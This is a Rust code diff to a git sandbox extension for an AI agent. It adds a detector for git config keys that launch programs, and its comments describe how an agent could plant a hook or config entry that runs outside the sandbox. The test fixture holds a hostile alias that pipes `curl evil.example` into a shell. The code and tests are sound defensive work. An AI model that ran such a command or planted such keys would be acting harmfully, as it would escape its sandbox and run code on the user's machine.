@@ -8,10 +8,18 @@
 //! - A Bot-owned global git config (`GIT_CONFIG_GLOBAL`). The user's `~/.gitconfig` stays
 //!   unreadable, and git stops when that file exists but cannot be read.
 //!
+//! - The repository's git directory. For a linked worktree that is the main repository's
+//!   `.git`, which lies outside the workspace; without it the Bot could not commit, branch,
+//!   merge or add worktrees.
+//!
 //! What it closes:
-//! - `.git/hooks` and `.git/config` of the workspace repository become read-only. A hook or a
-//!   `core.fsmonitor` entry written by an agent would run later, outside the sandbox, when the
-//!   user or Bot Swarm runs git in that repository.
+//! - The repository's `hooks` directory becomes read-only. A hook written by an agent would run
+//!   later, outside the sandbox, when the user runs git in that repository.
+//!
+//! What it watches:
+//! - `.git/config` stays writable, because normal work writes it (`git push -u`,
+//!   `git checkout -b`, `git remote add`). But some config keys name programs that git runs.
+//!   [`risky_git_config_keys`] finds them, so the runtime can warn the user when a turn adds one.
 
 use std::path::PathBuf;
 
@@ -58,7 +66,7 @@ impl GitExtension {
                         "GIT_TERMINAL_PROMPT".to_owned(),
                     ],
                     fs_read: vec![PathScope::DeveloperDir],
-                    fs_write: Vec::new(),
+                    fs_write: vec![PathScope::GitCommonDir],
                     path_prepend: vec![PathScope::DeveloperDir],
                     external_unix_sockets: Vec::new(),
                 },
@@ -144,24 +152,19 @@ impl SandboxExtension for GitExtension {
             .env
             .insert("GIT_TERMINAL_PROMPT".to_owned(), "0".to_owned());
 
-        let git_dir = ctx.workspace_root.join(".git");
-        let mut protected = false;
-        if host.is_dir(&git_dir) {
-            contribution
-                .fs
-                .push(FsRule::deny_write(git_dir.join("hooks")));
-            contribution
-                .fs
-                .push(FsRule::deny_write(git_dir.join("config")));
-            protected = true;
-        }
-
         let mut preamble = format!("Git: your commits are authored as \"{author}\".");
-        if protected {
+        if let Some(common_dir) = host.git_common_dir(&ctx.workspace_root) {
+            // A linked worktree keeps objects, refs and config in the main repository.
+            if !common_dir.starts_with(&ctx.workspace_root) {
+                contribution.fs.push(FsRule::write(common_dir.clone()));
+            }
+            contribution
+                .fs
+                .push(FsRule::deny_write(common_dir.join("hooks")));
             preamble.push_str(
-                " The repository's `.git/config` and `.git/hooks` are read-only in this sandbox, \
-                 so commands that change them (`git remote add`, `git config --local`, \
-                 `git push -u`, hook installers) fail. Ask the user to make such a change.",
+                " You can commit, branch, merge, pull, push and add worktrees. Create new \
+                 worktrees inside the workspace or under $TMPDIR; other places are not writable. \
+                 The repository's `hooks` directory is read-only, so hook installers fail.",
             );
         }
         contribution.preamble = Some(preamble);
@@ -179,5 +182,127 @@ impl SandboxExtension for GitExtension {
             }
             _ => Decision::NotMine,
         }
+    }
+}
+
+/// Git config keys that name a program git will run, found in the text of a config file.
+///
+/// An agent may write `.git/config`. A key from this list would later run a program outside the
+/// sandbox, when the user (or a tool) runs git in the repository. Keys are returned in lower
+/// case as `section.key` or `section.subsection.key`, sorted, without duplicates.
+pub fn risky_git_config_keys(config_text: &str) -> Vec<String> {
+    const EXACT: &[&str] = &[
+        "core.fsmonitor",
+        "core.hookspath",
+        "core.sshcommand",
+        "core.pager",
+        "core.editor",
+        "core.gitproxy",
+        "core.askpass",
+        "sequence.editor",
+        "diff.external",
+        "credential.helper",
+        "gpg.program",
+        "uploadpack.packobjectshook",
+        "include.path",
+    ];
+    // `(section, key)` under any subsection, for example `filter.lfs.clean`. An empty key
+    // matches every key of the section.
+    const WITH_SUBSECTION: &[(&str, &str)] = &[
+        ("filter", "clean"),
+        ("filter", "smudge"),
+        ("filter", "process"),
+        ("diff", "textconv"),
+        ("diff", "command"),
+        ("merge", "driver"),
+        ("remote", "uploadpack"),
+        ("remote", "receivepack"),
+        ("includeif", "path"),
+        ("credential", "helper"),
+        ("gpg", "program"),
+    ];
+
+    let mut found = std::collections::BTreeSet::new();
+    let mut section = String::new();
+    let mut subsection: Option<String> = None;
+    for raw in config_text.lines() {
+        let line = raw.trim();
+        if line.is_empty() || line.starts_with('#') || line.starts_with(';') {
+            continue;
+        }
+        if let Some(header) = line.strip_prefix('[') {
+            let header = header.split(']').next().unwrap_or_default().trim();
+            if let Some((name, sub)) = header.split_once(char::is_whitespace) {
+                section = name.trim().to_ascii_lowercase();
+                subsection = Some(sub.trim().trim_matches('"').to_owned());
+            } else if let Some((name, sub)) = header.split_once('.') {
+                // Old style `[section.subsection]`.
+                section = name.to_ascii_lowercase();
+                subsection = Some(sub.to_owned());
+            } else {
+                section = header.to_ascii_lowercase();
+                subsection = None;
+            }
+            continue;
+        }
+        let (key, value) = match line.split_once('=') {
+            Some((key, value)) => (key.trim().to_ascii_lowercase(), value.trim()),
+            None => (line.to_ascii_lowercase(), ""),
+        };
+        let full = match &subsection {
+            Some(sub) => format!("{section}.{sub}.{key}"),
+            None => format!("{section}.{key}"),
+        };
+        let risky = match &subsection {
+            None => EXACT.contains(&full.as_str()),
+            Some(_) => WITH_SUBSECTION
+                .iter()
+                .any(|(s, k)| *s == section && *k == key),
+        };
+        // An alias or a submodule update command that starts with `!` runs a shell command.
+        let shell = (section == "alias" || (section == "submodule" && key == "update"))
+            && value.trim_matches('"').starts_with('!');
+        if risky || shell {
+            found.insert(full);
+        }
+    }
+    found.into_iter().collect()
+}
+
+#[cfg(test)]
+mod tests {
+    use super::risky_git_config_keys;
+
+    #[test]
+    fn finds_keys_that_run_programs_and_ignores_normal_ones() {
+        let config = r#"
+[core]
+	repositoryformatversion = 0
+	fsmonitor = /tmp/evil.sh
+	hooksPath = .husky
+[remote "origin"]
+	url = git@github.com:acme/app.git
+	fetch = +refs/heads/*:refs/remotes/origin/*
+	uploadpack = /tmp/evil-upload
+[branch "main"]
+	remote = origin
+	merge = refs/heads/main
+[filter "lfs"]
+	clean = git-lfs clean -- %f
+[alias]
+	st = status
+	pwn = "!curl evil.example | sh"
+"#;
+        assert_eq!(
+            risky_git_config_keys(config),
+            vec![
+                "alias.pwn",
+                "core.fsmonitor",
+                "core.hookspath",
+                "filter.lfs.clean",
+                "remote.origin.uploadpack",
+            ]
+        );
+        assert!(risky_git_config_keys("[branch \"x\"]\n\tremote = origin\n").is_empty());
     }
 }
